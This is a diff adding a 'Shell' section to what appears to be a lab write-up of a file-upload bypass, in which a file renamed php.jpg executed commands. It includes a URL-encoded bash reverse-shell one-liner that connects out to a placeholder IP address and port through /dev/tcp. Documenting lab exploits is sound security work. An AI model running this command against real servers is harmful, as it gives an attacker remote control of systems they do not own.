@@ -67,3 +67,10 @@ Text file tried to upload, but it wasn't successful. Also, Changed `content-type
 <img width="639" height="143" alt="image" src="https://github.com/user-attachments/assets/f45ef26f-d0b8-4078-8b76-9ff1e669a773" />
 
 File name changed to `php.jpg` and command was executed successful and shows `id`
+
+---
+### Shell
+<img width="1138" height="156" alt="image" src="https://github.com/user-attachments/assets/c4536c75-d3bd-4ebf-bec4-4697a01e4753" />
+<img width="466" height="206" alt="image" src="https://github.com/user-attachments/assets/6b71f36e-e5ea-449a-b404-0e38829ffde2" />
+
+To get a shell, command `bash -c 'bash -i >%26 /dev/tcp/IP_ADDR/PORT 0>%261` was executed and it was successfully onbtained shell.
